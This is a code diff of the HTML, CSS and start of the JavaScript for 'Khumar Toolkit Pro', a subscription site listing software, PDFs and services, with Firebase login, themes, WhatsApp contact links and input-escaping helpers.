@@ -1,20 +1,1132 @@
-<!DOCTYPE html><html><head><meta charset="UTF-8">
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>KHUMAR TOOLKIT PRO - Premium Software, PDF, HTML & Services</title>
+<meta name="description" content="Khumar Toolkit Pro - Unlimited Premium Software, PDF, HTML, Useful Websites & Online Applying Services.">
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800&family=Orbitron:wght@700&family=Noto+Nastaliq+Urdu:wght@400;700&display=swap" rel="stylesheet">
+<style>
+body[data-theme="cyber"]{--bg:#0a0a1a;--surface:#151528;--card:#1a1a30;--primary:#ff00aa;--accent:#00f0ff;--green:#00ff88;--text:#fff;--muted:#8b93b8;--border:#2a2f5a;--danger:#ef4444;--header:#0a0a1a}
+body[data-theme="blue"]{--bg:#020617;--surface:#0c1a3a;--card:#122a5c;--primary:#2563eb;--accent:#38bdf8;--green:#22c55e;--text:#fff;--muted:#94a3b8;--border:#1e3a8a;--danger:#ef4444;--header:#020617}
+body[data-theme="dark"]{--bg:#000;--surface:#0f0f0f;--card:#1a1a1a;--primary:#e5e5e5;--accent:#a3a3a3;--green:#22c55e;--text:#fff;--muted:#888;--border:#2a2a2a;--danger:#ef4444;--header:#000}
+body[data-theme="purple"]{--bg:#150826;--surface:#2a0f4a;--card:#3a1563;--primary:#a855f7;--accent:#c084fc;--green:#00ff88;--text:#fff;--muted:#c4a8e0;--border:#5b21b6;--danger:#ef4444;--header:#150826}
+body[data-theme="green"]{--bg:#02120a;--surface:#0a2a16;--card:#0f3a1f;--primary:#22c55e;--accent:#4ade80;--green:#00ff88;--text:#fff;--muted:#86c99a;--border:#14532d;--danger:#ef4444;--header:#02120a}
+body[data-theme="red"]{--bg:#160404;--surface:#2a0a0a;--card:#3a1010;--primary:#ef4444;--accent:#f87171;--green:#22c55e;--text:#fff;--muted:#e0a8a8;--border:#7f1d1d;--danger:#ff5555;--header:#160404}
+body[data-theme="gold"]{--bg:#120d02;--surface:#2a1f05;--card:#3a2a07;--primary:#f59e0b;--accent:#fbbf24;--green:#22c55e;--text:#fff;--muted:#d4b97a;--border:#92400e;--danger:#ef4444;--header:#120d02}
+*{margin:0;padding:0;box-sizing:border-box;font-family:'Poppins',sans-serif;-webkit-tap-highlight-color:transparent}
+body{background:var(--bg);color:var(--text);min-height:100vh;background-image:radial-gradient(circle at 15% 15%,color-mix(in srgb,var(--primary) 12%,transparent) 0%,transparent 40%),radial-gradient(circle at 85% 85%,color-mix(in srgb,var(--accent) 12%,transparent) 0%,transparent 40%);transition:background .3s}
+.hidden{display:none!important}
+.container{padding:16px;max-width:640px;margin:0 auto}
+.btn{padding:13px;border-radius:12px;border:none;font-weight:700;font-size:14px;cursor:pointer;width:100%;display:block;text-align:center;text-decoration:none;color:#fff;transition:.2s;font-family:'Poppins'}
+.btn:active{transform:scale(.97)}
+.btn:disabled{opacity:.5;cursor:not-allowed}
+.btn-primary{background:linear-gradient(135deg,var(--primary),var(--accent));color:#fff;box-shadow:0 4px 15px color-mix(in srgb,var(--primary) 30%,transparent)}
+.btn-wa{background:#25D366;color:#fff}
+.btn-outline{background:transparent;border:1px solid var(--border);color:var(--text)}
+.btn-danger{background:var(--danger);color:#fff}
+.input{width:100%;padding:13px 15px;background:var(--surface);border:1.5px solid var(--border);border-radius:12px;color:var(--text);outline:none;margin-bottom:12px;font-size:14px;font-family:'Poppins';transition:.2s}
+.input:focus{border-color:var(--accent);box-shadow:0 0 0 3px color-mix(in srgb,var(--accent) 15%,transparent)}
+textarea.input{resize:vertical;min-height:80px}
+.auth-box{margin-top:5vh;background:var(--surface);padding:24px;border-radius:22px;border:1px solid var(--border);box-shadow:0 8px 40px rgba(0,0,0,.5)}
+.tabs{display:flex;background:var(--bg);border-radius:12px;padding:5px;margin-bottom:20px}
+.tab{flex:1;text-align:center;padding:11px;font-size:13px;font-weight:700;color:var(--muted);cursor:pointer;border-radius:9px;transition:.2s}
+.tab.active{background:linear-gradient(135deg,var(--primary),var(--accent));color:#fff}
+header{background:color-mix(in srgb,var(--header) 95%,transparent);padding:12px 16px;display:flex;justify-content:space-between;align-items:center;border-bottom:1px solid var(--border);position:sticky;top:0;z-index:100;backdrop-filter:blur(12px)}
+.logo{font-family:'Orbitron',sans-serif;font-size:14px;font-weight:700;color:var(--accent);text-shadow:0 0 12px color-mix(in srgb,var(--accent) 60%,transparent)}
+.header-actions{display:flex;gap:8px;align-items:center}
+.icon-btn{width:38px;height:38px;border-radius:50%;border:none;cursor:pointer;display:flex;align-items:center;justify-content:center;text-decoration:none}
+.wa-icon-btn{background:#25D366;box-shadow:0 0 12px rgba(37,211,102,.5)}
+.profile-btn{width:40px;height:40px;border-radius:50%;padding:0;background:transparent;border:2px solid var(--accent);cursor:pointer;overflow:hidden}
+.profile-btn img{width:100%;height:100%;object-fit:cover}
+.about-btn{width:38px;height:38px;border-radius:50%;background:#ffdd00;border:none;font-size:18px;cursor:pointer;display:flex;align-items:center;justify-content:center;position:relative}
+.about-dot{position:absolute;top:-2px;right:-2px;width:14px;height:14px;background:var(--danger);border-radius:50%;border:2px solid var(--bg);animation:pulseDot 1.5s infinite}
+@keyframes pulseDot{0%,100%{transform:scale(1);box-shadow:0 0 0 0 rgba(239,68,68,.7)}50%{transform:scale(1.1);box-shadow:0 0 0 6px rgba(239,68,68,0)}}
+.stats-banner{display:grid;grid-template-columns:repeat(2,1fr);gap:10px;margin-bottom:14px}
+.stat-box{background:var(--card);border:1px solid var(--border);border-radius:12px;padding:12px;text-align:center;box-shadow:0 4px 10px rgba(0,0,0,.2)}
+.stat-box .val{font-size:18px;font-weight:800;color:var(--accent);margin-bottom:2px}
+.stat-box .lbl{font-size:10.5px;color:var(--muted);font-weight:600;text-transform:uppercase}
+.notice-bar{background:linear-gradient(135deg,var(--primary),color-mix(in srgb,var(--primary) 70%,var(--accent)));color:#fff;padding:11px 16px;text-align:center;font-size:13px;font-weight:600;border-radius:12px;margin-bottom:12px}
+.category-grid{display:grid;grid-template-columns:repeat(2,1fr);gap:15px;padding:10px 0;text-align:center}
+.cat-box{background:var(--card);border:1px solid var(--border);border-radius:12px;cursor:pointer;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:15px 10px;transition:.2s;box-shadow:0 4px 10px rgba(0,0,0,0.3)}
+.cat-box:active{transform:scale(.95);border-color:var(--green)}
+.cat-icon{font-size:40px;margin-bottom:8px;filter:drop-shadow(0 0 10px rgba(0,255,136,0.3))}
+.cat-name{font-family:'Orbitron',sans-serif;font-size:12px;font-weight:700;color:var(--green);text-transform:uppercase;letter-spacing:.5px;text-shadow:0 0 5px rgba(0,255,136,0.5)}
+.tool-grid{display:grid;grid-template-columns:repeat(2,1fr);gap:12px}
+.tool-card{background:var(--card);border-radius:16px;overflow:hidden;cursor:pointer;border:1px solid var(--border);transition:.2s;position:relative}
+.tool-card:active{transform:scale(.97)}
+.tool-card.locked-card{opacity:.85}
+.lock-badge{position:absolute;top:8px;right:8px;background:var(--danger);color:#fff;font-size:10px;font-weight:800;padding:4px 8px;border-radius:8px;z-index:2}
+.tool-img{width:100%;height:105px;object-fit:cover;display:block;background:var(--surface)}
+.tool-info{padding:11px 10px;text-align:center}
+.tool-name{font-size:13px;font-weight:700;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.tool-dev{font-size:10.5px;color:var(--muted);margin-top:2px}
+.view-btn{margin-top:9px;padding:8px;background:linear-gradient(135deg,#00f0ff,#00a8ff) !important;color:#ffffff !important;border-radius:9px;font-size:11px;font-weight:800;text-align:center;border:1px solid #00f0ff !important;box-shadow:0 4px 10px rgba(0,240,255,0.4) !important}
+.view-btn.locked{background:#444;color:#aaa}
+.view-btn.locked-by-admin{background:var(--danger);color:#fff}
+.back-btn{display:inline-block;margin-bottom:14px;padding:8px 16px;background:var(--surface);color:var(--green);border:1px solid var(--green);border-radius:8px;font-weight:700;font-size:13px;cursor:pointer;text-decoration:none;box-shadow:0 0 10px rgba(0,255,136,0.2)}
+.mehndi-grid{display:grid;grid-template-columns:repeat(2,1fr);gap:10px;padding:10px 0}
+.mehndi-img{width:100%;aspect-ratio:1/1;object-fit:cover;border-radius:12px;cursor:pointer;border:1px solid var(--border);transition:.2s}
+.mehndi-img:active{transform:scale(.95)}
+.gallery-grid{display:grid;grid-template-columns:1fr;gap:16px}
+.gallery-card{background:var(--card);border-radius:16px;border:1px solid var(--border);overflow:hidden;box-shadow:0 4px 15px rgba(0,0,0,.3)}
+.gallery-img{width:100%;height:200px;object-fit:cover;display:block;background:var(--surface)}
+.gallery-info{padding:14px}
+.gallery-title{font-size:16px;font-weight:700;margin-bottom:4px}
+.gallery-meta{display:flex;justify-content:space-between;align-items:center;margin-top:10px}
+.gallery-price{font-size:16px;font-weight:800;color:var(--green)}
+.gallery-actions{display:flex;gap:10px}
+.gal-btn{padding:8px 14px;border-radius:8px;font-size:12px;font-weight:700;text-decoration:none;display:flex;align-items:center;gap:5px;color:#fff;border:none;cursor:pointer}
+.btn-wa-icon{background:#25D366;width:38px;height:38px;justify-content:center;border-radius:50%}
+.poetry-grid{display:grid;grid-template-columns:1fr;gap:16px}
+.poetry-box{background:var(--card);border:1px solid var(--border);border-radius:16px;padding:20px;position:relative;box-shadow:0 4px 15px rgba(0,0,0,.3)}
+.poetry-text{font-family:'Noto Nastaliq Urdu',serif;font-size:18px;line-height:2.2;text-align:center;direction:rtl;white-space:pre-wrap;margin-bottom:15px}
+.copy-btn{background:var(--accent);color:#000;border:none;padding:8px 15px;border-radius:8px;font-weight:bold;font-size:12px;cursor:pointer;display:block;margin:0 auto}
+.copy-btn:active{opacity:.8}
+.modal{position:fixed;inset:0;background:rgba(0,0,0,.85);backdrop-filter:blur(6px);z-index:1000;display:none;align-items:center;justify-content:center;padding:16px}
+.modal.open{display:flex}
+.modal-box{background:var(--surface);width:100%;max-width:420px;border-radius:20px;padding:22px;max-height:90vh;overflow-y:auto;border:1px solid var(--border);animation:slideUp .25s ease}
+@keyframes slideUp{from{opacity:0;transform:translateY(20px)}to{opacity:1;transform:translateY(0)}}
+.modal-header{display:flex;justify-content:space-between;align-items:center;margin-bottom:16px}
+.modal-close{background:none;border:none;color:var(--text);font-size:26px;cursor:pointer;line-height:1;width:34px;height:34px;border-radius:50%;display:flex;align-items:center;justify-content:center}
+.modal-close:hover{background:rgba(255,255,255,.1)}
+#toast{position:fixed;bottom:24px;left:50%;transform:translateX(-50%) translateY(120px);background:var(--surface);color:var(--text);padding:13px 22px;border-radius:30px;border:1.5px solid var(--accent);z-index:9999;transition:.3s;font-size:13px;max-width:90%;text-align:center;box-shadow:0 8px 30px rgba(0,0,0,.5)}
+#toast.show{transform:translateX(-50%) translateY(0)}
+.wa-float{position:fixed;bottom:20px;right:20px;width:58px;height:58px;background:#25D366;border-radius:50%;display:flex;align-items:center;justify-content:center;z-index:900;box-shadow:0 4px 20px rgba(37,211,102,.6);text-decoration:none}
+.plan-card{background:var(--bg);border:1.5px solid var(--border);border-radius:14px;padding:16px;margin-bottom:10px;text-align:center}
+.plan-card b{font-size:15px}
+.plan-price{font-size:18px;font-weight:800;color:var(--accent);margin:6px 0}
+.theme-btn{flex:1;min-width:76px;padding:9px 6px;border-radius:10px;border:1px solid var(--border);color:#fff;font-size:10.5px;font-weight:700;cursor:pointer;font-family:'Poppins'}
+.sidebar-avatar{width:84px;height:84px;border-radius:50%;margin:0 auto 10px;border:3px solid var(--accent);overflow:hidden}
+.sidebar-avatar img{width:100%;height:100%;object-fit:cover}
+.plan-badge{display:inline-block;padding:5px 14px;border-radius:20px;font-size:11.5px;font-weight:700;margin-top:6px}
+.plan-active{background:rgba(0,255,136,.15);color:var(--green);border:1px solid rgba(0,255,136,.3)}
+.plan-none{background:rgba(255,255,255,.08);color:var(--muted)}
+.plan-expired{background:rgba(239,68,68,.15);color:var(--danger)}
+.about-avatar{width:90px;height:90px;border-radius:50%;object-fit:cover;border:3px solid #ffdd00}
+.about-alert{display:none;background:linear-gradient(135deg,#ef4444,#ff00aa);color:#fff;padding:12px;border-radius:12px;font-size:13.5px;font-weight:700;margin:12px 0;line-height:1.5}
+.about-alert.show{display:block}
+.detail-slider{display:flex;overflow-x:auto;gap:10px;scroll-snap-type:x mandatory;padding-bottom:8px;margin-bottom:14px;scrollbar-width:none}
+.detail-slider::-webkit-scrollbar{display:none}
+.detail-slider img{height:180px;min-width:85%;object-fit:cover;border-radius:14px;scroll-snap-align:center;border:1px solid var(--border);background:var(--card);cursor:pointer}
+.detail-title{font-size:17px;font-weight:800;margin-bottom:4px}
+.detail-dev{font-size:12.5px;color:var(--accent);font-weight:600;margin-bottom:12px}
+.detail-section{background:var(--card);border:1px solid var(--border);border-radius:12px;padding:14px;margin-bottom:12px}
+.detail-label{font-size:11px;color:var(--muted);text-transform:uppercase;letter-spacing:.5px;font-weight:700;margin-bottom:6px}
+.detail-desc{font-size:13.5px;line-height:1.7;color:var(--text);white-space:pre-wrap}
+.detail-lock-msg{background:rgba(239,68,68,.15);border:1px solid rgba(239,68,68,.3);color:#ff7b7b;padding:12px;border-radius:10px;font-size:13px;font-weight:600;text-align:center;margin-bottom:12px}
+.sub-badge{display:inline-block;padding:5px 12px;border-radius:20px;font-size:11.5px;font-weight:700;margin-bottom:12px}
+.sub-active{background:rgba(0,255,136,.15);color:var(--green);border:1px solid rgba(0,255,136,.3)}
+.sub-inactive{background:rgba(239,68,68,.15);color:var(--danger);border:1px solid rgba(239,68,68,.3)}
+.slider-dots{display:flex;justify-content:center;gap:6px;margin-bottom:14px}
+.slider-dot{width:7px;height:7px;border-radius:50%;background:var(--border);transition:.2s}
+.slider-dot.active{background:var(--accent);width:20px;border-radius:4px}
+.stars{display:flex;gap:4px;font-size:24px;cursor:pointer;justify-content:center;margin-bottom:10px}
+.star{color:#555;transition:.2s}
+.star.active{color:#fbbf24}
+.review-item{background:var(--bg);padding:10px;border-radius:10px;margin-bottom:8px;font-size:12px}
+.review-user{font-weight:700;color:var(--accent);margin-bottom:4px}
+.review-stars{color:#fbbf24;font-size:11px;margin-bottom:4px}
+.pay-icons{display:flex;gap:15px;justify-content:center;margin:16px 0}
+.pay-icon{width:80px;height:60px;border-radius:12px;background:var(--card);border:2px solid transparent;display:flex;align-items:center;justify-content:center;cursor:pointer;transition:.2s;padding:6px;overflow:hidden}
+.pay-icon:hover{transform:translateY(-3px);box-shadow:0 4px 12px rgba(0,0,0,0.3)}
+.pay-icon img{width:100%;height:100%;object-fit:contain;border-radius:8px}
+.pay-icon.jc{border-color:#ff3b30}
+.pay-icon.ep{border-color:#4cd964}
+#image-viewer{position:fixed;inset:0;background:rgba(0,0,0,.95);z-index:99999;display:none;align-items:center;justify-content:center}
+#image-viewer img{max-width:100%;max-height:100%;object-fit:contain}
+#image-viewer .close-viewer{position:absolute;top:15px;right:15px;background:rgba(255,255,255,0.2);color:#fff;border:none;font-size:28px;width:44px;height:44px;border-radius:50%;cursor:pointer;display:flex;align-items:center;justify-content:center;z-index:2}
+</style>
+</head>
+<body data-theme="cyber">
+<div id="toast"></div>
+
+<div id="image-viewer" onclick="closeViewer()">
+    <button class="close-viewer" onclick="closeViewer()">×</button>
+    <img id="viewer-img" src="" alt="Preview">
+</div>
+
+<div id="auth-page" class="container">
+<div class="auth-box">
+<div style="text-align:center;margin-bottom:12px">
+<div style="width:72px;height:72px;margin:0 auto;border-radius:50%;border:3px solid var(--accent);overflow:hidden">
+<img src="https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg" style="width:100%;height:100%;object-fit:cover">
+</div>
+</div>
+<h2 style="text-align:center;color:var(--accent);font-size:20px">KHUMAR TOOLKIT PRO</h2>
+<p style="text-align:center;font-size:11px;color:var(--muted);margin-bottom:18px">by KHUMAR ALI UNAR</p>
+<div class="tabs">
+<div class="tab active" onclick="switchAuth('login')">Login</div>
+<div class="tab" onclick="switchAuth('signup')">Sign Up</div>
+</div>
+<div id="login-form">
+<input id="l-user" class="input" placeholder="Username" autocomplete="username" maxlength="50">
+<input type="password" id="l-pass" class="input" placeholder="Password" autocomplete="current-password" maxlength="128">
+<button class="btn btn-primary" id="btn-login" onclick="doLogin()">LOGIN</button>
+</div>
+<div id="signup-form" class="hidden">
+<input id="s-name" class="input" placeholder="Full Name *" maxlength="100">
+<input id="s-user" class="input" placeholder="Username *" maxlength="50" autocomplete="username">
+<input id="s-email" class="input" placeholder="Email *" type="email" maxlength="200" autocomplete="email">
+<input type="password" id="s-pass" class="input" placeholder="Password (min 8 chars) *" maxlength="128" autocomplete="new-password">
+<button class="btn btn-primary" id="btn-signup" onclick="doSignup()">CREATE ACCOUNT</button>
+</div>
+</div>
+</div>
+
+<div id="main-page" class="hidden">
+<header>
+<div class="logo">KHUMAR TOOLKIT PRO</div>
+<div class="header-actions">
+<a href="https://whatsapp.com/channel/0029VbCnQKG3gvWRRbDxwv0l" target="_blank" rel="noopener noreferrer" class="icon-btn wa-icon-btn"><img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" style="width:22px;height:22px" alt="WA"></a>
+<button class="about-btn" onclick="openAbout()">👤<span id="aboutDot" class="about-dot hidden"></span></button>
+<button class="profile-btn" onclick="openModal('sidebar')"><img src="https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg" alt="Profile"></button>
+</div>
+</header>
+<div class="container">
+
+<div class="stats-banner" id="stats-banner">
+    <div class="stat-box"><div class="val" id="stat-buy-plan">0</div><div class="lbl">Plan Buy</div></div>
+    <div class="stat-box"><div class="val" id="stat-free-users">0</div><div class="lbl">Free Users</div></div>
+    <div class="stat-box"><div class="val" id="stat-paid-users">0</div><div class="lbl">Paid Users</div></div>
+    <div class="stat-box"><div class="val" id="stat-total-tools">0</div><div class="lbl">Total Tools</div></div>
+</div>
+
+<div id="mainNotice" class="hidden"><div class="notice-bar" id="mainNoticeText"></div></div>
+
+<div style="position:relative;margin-bottom:12px">
+<input type="text" id="search-input" class="input" placeholder="🔍 Search globally..." oninput="searchTools(this.value)" style="margin-bottom:0;padding-left:40px" maxlength="100">
+</div>
+
+<div id="main-categories-view">
+    <div class="category-grid" id="main-cat-grid"></div>
+</div>
+
+<div id="sub-categories-view" class="hidden">
+    <button class="back-btn" onclick="goBackMain()">⬅ Back to Main</button>
+    <div class="category-grid" id="sub-cat-grid"></div>
+</div>
+
+<div id="tools-view" class="hidden">
+    <button class="back-btn" id="back-btn-tools" onclick="goBackLevel()">⬅ Back</button>
+    <div class="tool-grid" id="tools-grid"></div>
+</div>
+
+</div>
+</div>
+
+<div class="modal" id="sidebar">
+<div class="modal-box" style="margin-left:auto;height:100%;border-radius:20px 0 0 20px;width:86%;max-width:340px">
+<div class="modal-header"><h3>Menu</h3><button class="modal-close" onclick="closeModal('sidebar')">×</button></div>
+<div style="text-align:center;margin-bottom:16px">
+<div class="sidebar-avatar"><img src="https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg" alt="avatar"></div>
+<h4 id="user-name">User</h4>
+<p style="font-size:11px;color:var(--muted);margin-bottom:6px">KHUMAR ALI UNAR</p>
+<div id="user-plan" class="plan-badge plan-none">FREE Plan</div>
+</div>
+
+<button class="btn btn-primary" style="margin-bottom:8px" onclick="closeModal('sidebar');showPlans()">💎 Upgrade Plan</button>
+<button class="btn btn-outline" style="margin-bottom:8px;border-color:var(--accent);color:var(--accent)" onclick="showPaymentInfo()">💳 Payment Details</button>
+<button class="btn btn-outline" style="margin-bottom:8px" onclick="openEditProfile()">✏️ Edit Profile</button>
+<button class="btn btn-outline" style="margin-bottom:14px" onclick="openToolRequest()">➕ Request a Tool</button>
+<button class="btn btn-outline" style="margin-bottom:14px;border-color:#25D366;color:#25D366;font-weight:700" onclick="openOwnerChat()">💬 Chat with Owner</button>
+
+<div style="margin-bottom:14px">
+<p style="font-size:12px;font-weight:700;margin-bottom:8px;color:var(--muted)">🎨 THEMES</p>
+<div style="display:flex;flex-wrap:wrap;gap:6px">
+<button class="theme-btn" style="background:#2563eb" onclick="setTheme('blue')">BLUE</button>
+<button class="theme-btn" style="background:#000;border-color:#444" onclick="setTheme('dark')">DARK</button>
+<button class="theme-btn" style="background:#a855f7" onclick="setTheme('purple')">PURPLE</button>
+<button class="theme-btn" style="background:#22c55e" onclick="setTheme('green')">GREEN</button>
+<button class="theme-btn" style="background:#ef4444" onclick="setTheme('red')">RED</button>
+<button class="theme-btn" style="background:#f59e0b;color:#000" onclick="setTheme('gold')">GOLD</button>
+<button class="theme-btn" style="background:linear-gradient(135deg,#ff00aa,#00f0ff)" onclick="setTheme('cyber')">CYBER</button>
+</div>
+</div>
+<a href="https://whatsapp.com/channel/0029VbCnQKG3gvWRRbDxwv0l" target="_blank" rel="noopener noreferrer" class="btn btn-outline" style="margin-bottom:8px;display:flex;align-items:center;justify-content:center;gap:8px;font-size:13px"><img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" style="width:18px;height:18px" alt="WA"> WhatsApp Channel</a>
+<a href="https://wa.me/923140239719" target="_blank" rel="noopener noreferrer" class="btn btn-outline" style="margin-bottom:14px;display:flex;align-items:center;justify-content:center;gap:8px;font-size:13px"><img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" style="width:18px;height:18px" alt="WA"> 03140239719</a>
+<button class="btn btn-danger" onclick="doLogout()">Logout</button>
+</div>
+</div>
+
+<div class="modal" id="chat-modal">
+<div class="modal-box">
+<div class="modal-header"><h3>Chat with Owner</h3><button class="modal-close" onclick="closeModal('chat-modal')">×</button></div>
+<p style="font-size:12px;color:var(--muted);margin-bottom:12px">Apna message likhein, ye direct Owner ke WhatsApp par jayega.</p>
+<textarea id="owner-chat-text" class="input" placeholder="Apna message yahan likhein..." style="min-height:100px" maxlength="1000"></textarea>
+<button class="btn btn-wa" onclick="sendOwnerChat()" style="display:flex;align-items:center;justify-content:center;gap:8px">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" style="width:20px;height:20px" alt="WA"> Send on WhatsApp
+</button>
+</div>
+</div>
+
+<div class="modal" id="plans-modal">
+<div class="modal-box">
+<div class="modal-header"><h3>Premium Plans</h3><button class="modal-close" onclick="closeModal('plans-modal')">×</button></div>
+<div id="plans-list"></div>
+</div>
+</div>
+
+<div class="modal" id="payment-modal">
+<div class="modal-box">
+<div class="modal-header"><h3>Payment Details</h3><button class="modal-close" onclick="closeModal('payment-modal')">×</button></div>
+<div id="payment-details"></div>
+</div>
+</div>
+
+<div class="modal" id="edit-profile-modal">
+<div class="modal-box">
+<div class="modal-header"><h3>Edit Profile</h3><button class="modal-close" onclick="closeModal('edit-profile-modal')">×</button></div>
+<input type="text" id="edit-name" class="input" placeholder="Full Name" maxlength="100">
+<input type="text" id="edit-user" class="input" placeholder="Username" disabled style="opacity:0.6">
+<button class="btn btn-primary" onclick="saveProfile()">💾 Save Changes</button>
+</div>
+</div>
+
+<div class="modal" id="tool-request-modal">
+<div class="modal-box">
+<div class="modal-header"><h3>Request a Tool</h3><button class="modal-close" onclick="closeModal('tool-request-modal')">×</button></div>
+<p style="font-size:12px;color:var(--muted);margin-bottom:12px">Kaunse tool ki zaroorat hai? Admin ko message bhejein.</p>
+<textarea id="req-tool-text" class="input" placeholder="Tool ka naam ya detail likhein..." maxlength="500"></textarea>
+<button class="btn btn-primary" onclick="submitToolRequest()">🚀 Send Request</button>
+</div>
+</div>
+
+<div class="modal" id="aboutModal">
+<div class="modal-box" style="text-align:center">
+<div class="modal-header"><h3>About</h3><button class="modal-close" onclick="closeAbout()">×</button></div>
+<img src="https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg" class="about-avatar" alt="Owner">
+<h2 style="margin:12px 0 4px">KHUMAR ALI UNAR</h2>
+<p style="color:#ffdd00;font-weight:700;margin:0;font-size:13px">Founder — KHUMAR TOOLKIT PRO</p>
+<div id="aboutAlert" class="about-alert"><span>📢</span> <span id="aboutAlertText"></span></div>
+<p style="font-size:12.5px;line-height:1.6;color:var(--muted);margin:14px 0;text-align:left">
+<b>Disclaimer:</b> Is application/website par mojood tamam Apps, Software, PDFs, aur tools sirf Educational purposes ke liye hain. Kisi bhi ghalat istemal ki mukammal zimmedari user ki khud ki hogi. Khumar Toolkit Pro ya iske admin ki koi zimmedari nahi hogi.
+</p>
+<a href="https://whatsapp.com/channel/0029VbCnQKG3gvWRRbDxwv0l" target="_blank" rel="noopener noreferrer" style="display:block;background:#25D366;color:#fff;text-decoration:none;padding:11px;border-radius:12px;font-weight:800;margin-bottom:8px;font-size:13px">📢 WhatsApp Channel Join Karein</a>
+<a href="https://chat.whatsapp.com/ETqawirddJ9FzrRrAZp8VA" target="_blank" rel="noopener noreferrer" style="display:block;background:#ffdd00;color:#000;text-decoration:none;padding:11px;border-radius:12px;font-weight:800;font-size:13px">💬 WhatsApp Group Join Karein</a>
+</div>
+</div>
+
+<div class="modal" id="owner-modal">
+<div class="modal-box" style="text-align:center">
+<div class="modal-header"><h3>Owner Details</h3><button class="modal-close" onclick="closeModal('owner-modal')">×</button></div>
+<img src="https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg" class="about-avatar" style="margin-bottom:10px" alt="Owner">
+<h2 style="margin:0 0 10px">KHUMAR ALI UNAR</h2>
+<div style="display:flex;flex-direction:column;gap:10px">
+    <a href="https://whatsapp.com/channel/0029VbCnQKG3gvWRRbDxwv0l" target="_blank" rel="noopener noreferrer" style="display:flex;align-items:center;justify-content:center;gap:8px;background:#25D366;color:#fff;padding:12px;border-radius:12px;font-weight:700;text-decoration:none;font-size:14px"><img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" style="width:22px;height:22px" alt="WA"> Main WhatsApp Channel</a>
+    <a href="https://chat.whatsapp.com/ETqawirddJ9FzrRrAZp8VA" target="_blank" rel="noopener noreferrer" style="display:flex;align-items:center;justify-content:center;gap:8px;background:#25D366;color:#fff;padding:12px;border-radius:12px;font-weight:700;text-decoration:none;font-size:14px"><img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" style="width:22px;height:22px" alt="WA"> Backup Group / Channel</a>
+    <a href="https://wa.me/923140239719" target="_blank" rel="noopener noreferrer" style="display:flex;align-items:center;justify-content:center;gap:8px;background:transparent;border:1.5px solid #25D366;color:#fff;padding:12px;border-radius:12px;font-weight:700;text-decoration:none;font-size:14px"><img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" style="width:22px;height:22px" alt="WA"> Direct WhatsApp Message</a>
+</div>
+</div>
+</div>
+
+<div class="modal" id="tool-detail-modal">
+<div class="modal-box" style="max-width:460px">
+<div class="modal-header"><h3>Details</h3><button class="modal-close" onclick="closeToolDetail()">×</button></div>
+<div id="tool-detail-content"></div>
+</div>
+</div>
+
+<a href="https://wa.me/923140239719?text=Assalam-o-Alaikum%20Khumar%20Bhai" target="_blank" rel="noopener noreferrer" class="wa-float"><img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" style="width:32px;height:32px" alt="WA"></a>
+
+<script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
+<script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-database.js"></script>
+<script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app-check.js"></script>
+<script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-auth.js"></script>
 <script>
-document.addEventListener('contextmenu', e => e.preventDefault());
-document.addEventListener('keydown', e => {
-  if(e.key === 'F12' || (e.ctrlKey && e.shiftKey && ['I','J','C'].includes(e.key))) e.preventDefault();
+const firebaseConfig={apiKey:"AIzaSyBC88KkdzDcQ2OBhKjgDpAwf91whbTGuRw",authDomain:"khumar-toolkit-pro.firebaseapp.com",projectId:"khumar-toolkit-pro",databaseURL:"https://khumar-toolkit-pro-default-rtdb.asia-southeast1.firebasedatabase.app/",storageBucket:"khumar-toolkit-pro.firebasestorage.app",messagingSenderId:"774600867990",appId:"1:774600867990:web:9e398320d0c6ad430902b7"};
+if(!firebase.apps.length)firebase.initializeApp(firebaseConfig);
+const db=firebase.database();
+const auth=firebase.auth();
+const appCheck=firebase.appCheck();
+appCheck.activate('6Le_9k4uAAAAAOvfhii_quRn1Y1o61mIOoAlUdDl', true);
+
+// ============ SECURITY HELPERS ============
+function esc(s){
+  return String(s==null?'':s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+function safeUrl(u){
+  if(!u || typeof u!=='string') return '';
+  try{ const url=new URL(u); if(url.protocol==='http:'||url.protocol==='https:') return u; }catch(e){}
+  return '';
+}
+function safePhone(p){
+  if(!p) return '';
+  return String(p).replace(/[^\d]/g,'').slice(0,20);
+}
+function openSafe(u){
+  const s=safeUrl(u);
+  if(!s) return showToast('❌ Invalid link');
+  window.open(s,'_blank','noopener,noreferrer');
+}
+
+// ============ STATE ============
+let currentUser=null, currentUserRef=null, currentReviewRef=null;
+let currentCat='', currentSubCat='', searchQuery='', viewLevel='main';
+let lastScrollPosition=0;
+let isSigningUp=false;
+let toolsListenerAttached=false;
+let appSettings={wa:'923140239719',ep:'03473006393',jc:'03093810212',plans:{silver:299,gold:899,diamond:2499,platinum:4999},notice:'',announcement:'',announcementId:''};
+let adminSettings={globalLock:false,locks:{}};
+let toolsCache={};
+window.allTools=toolsCache;
+
